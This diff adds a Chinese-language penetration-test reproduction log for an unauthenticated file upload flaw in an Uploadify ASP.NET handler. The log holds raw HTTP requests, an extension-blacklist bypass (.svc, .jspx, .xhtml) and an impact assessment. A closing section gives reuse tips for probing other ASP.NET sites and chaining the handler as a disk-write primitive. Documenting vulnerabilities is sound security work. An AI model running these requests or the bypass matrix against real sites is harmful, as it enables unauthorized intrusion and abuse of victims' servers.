@@ -1,0 +1,73 @@
+### 原始复现记录（实测四步，已脱敏）
+
+#### 1) 未鉴权上传 .txt 成功并回显服务端生成路径
+POST /uploadify/UploadHandler.ashx HTTP/1.1
+Host: <TARGET>
+Content-Type: multipart/form-data; boundary=----X
+
+------X
+Content-Disposition: form-data; name="Filedata"; filename="probe.png.txt"
+Content-Type: text/plain
+
+ARTEXPROBE-1793718442
+------X--
+
+HTTP/1.1 200 OK
+Content-Type: text/html; charset=utf-8
+Content-Length: 49
+
+20261103/d5d2f81c-619a-4f1c-ab1f-60fe3cceacd7.txt
+
+#### 2) 阴性对照：.aspx 被扩展名黑名单拒绝
+POST /uploadify/UploadHandler.ashx HTTP/1.1
+Host: <TARGET>
+Content-Type: multipart/form-data; boundary=----X
+
+------X
+Content-Disposition: form-data; name="Filedata"; filename="probe.aspx"
+Content-Type: image/jpeg
+
+<%@ Page Language="C#" %><%= "ARTEX_EXEC" %>
+------X--
+
+HTTP/1.1 403 Forbidden
+Content-Length: 1099
+
+禁止上传的文件扩展名! [filedata] : "probe.aspx"
+
+#### 3) 黑名单漏项：.svc（.jspx / .xhtml 同样通过）
+POST /uploadify/UploadHandler.ashx HTTP/1.1
+Host: <TARGET>
+Content-Type: multipart/form-data; boundary=----X
+
+------X
+Content-Disposition: form-data; name="Filedata"; filename="t.svc"
+Content-Type: text/plain
+
+ARTEXPROBE
+------X--
+
+HTTP/1.1 200 OK
+
+20261103/6ebc93cb-7775-490d-bba4-16c93aaaedb3.svc
+
+#### 4) 落地路径不可 Web 访问 → 无法升级 webshell
+GET /uploadify/20261103/d5d2f81c-619a-4f1c-ab1f-60fe3cceacd7.txt HTTP/1.1
+Host: <TARGET>
+
+HTTP/1.1 404 Not Found
+Content-Length: 5195
+(IIS 7.5 详细错误 404.0)
+
+---
+判定小结：
+- 未鉴权任意文件上传：成立（.txt 直接 200，.svc/.jspx/.xhtml 绕过黑名单）
+- 扩展名校验：存在但是黑名单（.aspx 明确 403），漏项多
+- 文件名与路径：服务端生成 <yyyymmdd>/<uuid>.<ext>，客户端不可控路径
+- webshell：不成立（落地目录不在 Web 根，404）
+- 剩余影响：任意匿名写盘（磁盘耗尽）/ 文件托管滥用；组件配置不当的证据
+
+复用提示（其它 ASP.NET 站）：
+1. 先试 .txt 基线，再试 .aspx 阴性对照，最后跑 .svc/.jspx/.xhtml/.shtml/.ashx.txt 矩阵。
+2. 一定回读落地 URL 判上限；404 时看 IIS 详细错误页泄露的物理路径，确认上传目录与 webroot 的关系。
+3. 若同站另有上传入口落在 Web 根内（例如后台附件目录），可把该 handler 当"写盘原语"配合使用。
